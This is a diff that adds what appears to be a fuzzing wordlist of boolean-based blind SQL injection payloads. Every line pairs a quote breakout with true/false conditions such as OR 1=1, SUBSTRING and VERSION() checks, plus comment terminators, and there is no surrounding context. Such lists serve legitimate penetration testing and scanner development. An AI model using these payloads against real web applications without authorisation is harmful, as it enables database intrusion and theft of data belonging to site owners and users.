@@ -1,0 +1,234 @@
+' AND 1=1--
+' AND 1=1#
+' AND 1=1
+' AND 1=2--
+' AND 1=2#
+' AND 1=2
+' AND '1'='1'--
+' AND '1'='1'#
+' AND '1'='1'
+' AND 'a'='a'--
+' AND 'a'='a'#
+' AND 'a'='a'
+' AND 'a'='b'--
+' AND 'a'='b'#
+' AND 'a'='b'
+' AND 2>1--
+' AND 2>1#
+' AND 2>1
+' AND 3<2--
+' AND 3<2#
+' AND 3<2
+' AND (SELECT 1)=(SELECT 1)--
+' AND (SELECT 1)=(SELECT 1)#
+' AND (SELECT 1)=(SELECT 1)
+' AND (SELECT 1)=(SELECT 2)--
+' AND (SELECT 1)=(SELECT 2)#
+' AND (SELECT 1)=(SELECT 2)
+' AND ASCII('a')=97--
+' AND ASCII('a')=97#
+' AND ASCII('a')=97
+' AND LENGTH('abc')=3--
+' AND LENGTH('abc')=3#
+' AND LENGTH('abc')=3
+' AND SUBSTRING('abc',1,1)='a'--
+' AND SUBSTRING('abc',1,1)='a'#
+' AND SUBSTRING('abc',1,1)='a'
+' AND VERSION() IS NOT NULL--
+' AND VERSION() IS NOT NULL#
+' AND VERSION() IS NOT NULL
+" AND 1=1--
+" AND 1=1#
+" AND 1=1
+" AND 1=2--
+" AND 1=2#
+" AND 1=2
+" AND '1'='1'--
+" AND '1'='1'#
+" AND '1'='1'
+" AND 'a'='a'--
+" AND 'a'='a'#
+" AND 'a'='a'
+" AND 'a'='b'--
+" AND 'a'='b'#
+" AND 'a'='b'
+" AND 2>1--
+" AND 2>1#
+" AND 2>1
+" AND 3<2--
+" AND 3<2#
+" AND 3<2
+" AND (SELECT 1)=(SELECT 1)--
+" AND (SELECT 1)=(SELECT 1)#
+" AND (SELECT 1)=(SELECT 1)
+" AND (SELECT 1)=(SELECT 2)--
+" AND (SELECT 1)=(SELECT 2)#
+" AND (SELECT 1)=(SELECT 2)
+" AND ASCII('a')=97--
+" AND ASCII('a')=97#
+" AND ASCII('a')=97
+" AND LENGTH('abc')=3--
+" AND LENGTH('abc')=3#
+" AND LENGTH('abc')=3
+" AND SUBSTRING('abc',1,1)='a'--
+" AND SUBSTRING('abc',1,1)='a'#
+" AND SUBSTRING('abc',1,1)='a'
+" AND VERSION() IS NOT NULL--
+" AND VERSION() IS NOT NULL#
+" AND VERSION() IS NOT NULL
+' OR 1=1--
+' OR 1=1#
+' OR 1=1
+' OR 1=2--
+' OR 1=2#
+' OR 1=2
+' OR '1'='1'--
+' OR '1'='1'#
+' OR '1'='1'
+' OR 'a'='a'--
+' OR 'a'='a'#
+' OR 'a'='a'
+' OR 'a'='b'--
+' OR 'a'='b'#
+' OR 'a'='b'
+' OR 2>1--
+' OR 2>1#
+' OR 2>1
+' OR 3<2--
+' OR 3<2#
+' OR 3<2
+' OR (SELECT 1)=(SELECT 1)--
+' OR (SELECT 1)=(SELECT 1)#
+' OR (SELECT 1)=(SELECT 1)
+' OR (SELECT 1)=(SELECT 2)--
+' OR (SELECT 1)=(SELECT 2)#
+' OR (SELECT 1)=(SELECT 2)
+' OR ASCII('a')=97--
+' OR ASCII('a')=97#
+' OR ASCII('a')=97
+' OR LENGTH('abc')=3--
+' OR LENGTH('abc')=3#
+' OR LENGTH('abc')=3
+' OR SUBSTRING('abc',1,1)='a'--
+' OR SUBSTRING('abc',1,1)='a'#
+' OR SUBSTRING('abc',1,1)='a'
+' OR VERSION() IS NOT NULL--
+' OR VERSION() IS NOT NULL#
+' OR VERSION() IS NOT NULL
+" OR 1=1--
+" OR 1=1#
+" OR 1=1
+" OR 1=2--
+" OR 1=2#
+" OR 1=2
+" OR '1'='1'--
+" OR '1'='1'#
+" OR '1'='1'
+" OR 'a'='a'--
+" OR 'a'='a'#
+" OR 'a'='a'
+" OR 'a'='b'--
+" OR 'a'='b'#
+" OR 'a'='b'
+" OR 2>1--
+" OR 2>1#
+" OR 2>1
+" OR 3<2--
+" OR 3<2#
+" OR 3<2
+" OR (SELECT 1)=(SELECT 1)--
+" OR (SELECT 1)=(SELECT 1)#
+" OR (SELECT 1)=(SELECT 1)
+" OR (SELECT 1)=(SELECT 2)--
+" OR (SELECT 1)=(SELECT 2)#
+" OR (SELECT 1)=(SELECT 2)
+" OR ASCII('a')=97--
+" OR ASCII('a')=97#
+" OR ASCII('a')=97
+" OR LENGTH('abc')=3--
+" OR LENGTH('abc')=3#
+" OR LENGTH('abc')=3
+" OR SUBSTRING('abc',1,1)='a'--
+" OR SUBSTRING('abc',1,1)='a'#
+" OR SUBSTRING('abc',1,1)='a'
+" OR VERSION() IS NOT NULL--
+" OR VERSION() IS NOT NULL#
+" OR VERSION() IS NOT NULL
+' AND NOT 1=1--
+' AND NOT 1=1#
+' AND NOT 1=1
+' AND NOT 1=2--
+' AND NOT 1=2#
+' AND NOT 1=2
+' AND NOT '1'='1'--
+' AND NOT '1'='1'#
+' AND NOT '1'='1'
+' AND NOT 'a'='a'--
+' AND NOT 'a'='a'#
+' AND NOT 'a'='a'
+' AND NOT 'a'='b'--
+' AND NOT 'a'='b'#
+' AND NOT 'a'='b'
+' AND NOT 2>1--
+' AND NOT 2>1#
+' AND NOT 2>1
+' AND NOT 3<2--
+' AND NOT 3<2#
+' AND NOT 3<2
+' AND NOT (SELECT 1)=(SELECT 1)--
+' AND NOT (SELECT 1)=(SELECT 1)#
+' AND NOT (SELECT 1)=(SELECT 1)
+' AND NOT (SELECT 1)=(SELECT 2)--
+' AND NOT (SELECT 1)=(SELECT 2)#
+' AND NOT (SELECT 1)=(SELECT 2)
+' AND NOT ASCII('a')=97--
+' AND NOT ASCII('a')=97#
+' AND NOT ASCII('a')=97
+' AND NOT LENGTH('abc')=3--
+' AND NOT LENGTH('abc')=3#
+' AND NOT LENGTH('abc')=3
+' AND NOT SUBSTRING('abc',1,1)='a'--
+' AND NOT SUBSTRING('abc',1,1)='a'#
+' AND NOT SUBSTRING('abc',1,1)='a'
+' AND NOT VERSION() IS NOT NULL--
+' AND NOT VERSION() IS NOT NULL#
+' AND NOT VERSION() IS NOT NULL
+" AND NOT 1=1--
+" AND NOT 1=1#
+" AND NOT 1=1
+" AND NOT 1=2--
+" AND NOT 1=2#
+" AND NOT 1=2
+" AND NOT '1'='1'--
+" AND NOT '1'='1'#
+" AND NOT '1'='1'
+" AND NOT 'a'='a'--
+" AND NOT 'a'='a'#
+" AND NOT 'a'='a'
+" AND NOT 'a'='b'--
+" AND NOT 'a'='b'#
+" AND NOT 'a'='b'
+" AND NOT 2>1--
+" AND NOT 2>1#
+" AND NOT 2>1
+" AND NOT 3<2--
+" AND NOT 3<2#
+" AND NOT 3<2
+" AND NOT (SELECT 1)=(SELECT 1)--
+" AND NOT (SELECT 1)=(SELECT 1)#
+" AND NOT (SELECT 1)=(SELECT 1)
+" AND NOT (SELECT 1)=(SELECT 2)--
+" AND NOT (SELECT 1)=(SELECT 2)#
+" AND NOT (SELECT 1)=(SELECT 2)
+" AND NOT ASCII('a')=97--
+" AND NOT ASCII('a')=97#
+" AND NOT ASCII('a')=97
+" AND NOT LENGTH('abc')=3--
+" AND NOT LENGTH('abc')=3#
+" AND NOT LENGTH('abc')=3
+" AND NOT SUBSTRING('abc',1,1)='a'--
+" AND NOT SUBSTRING('abc',1,1)='a'#
+" AND NOT SUBSTRING('abc',1,1)='a'
+" AND NOT VERSION() IS NOT NULL--
+" AND NOT VERSION() IS NOT NULL#
+" AND NOT VERSION() IS NOT NULL
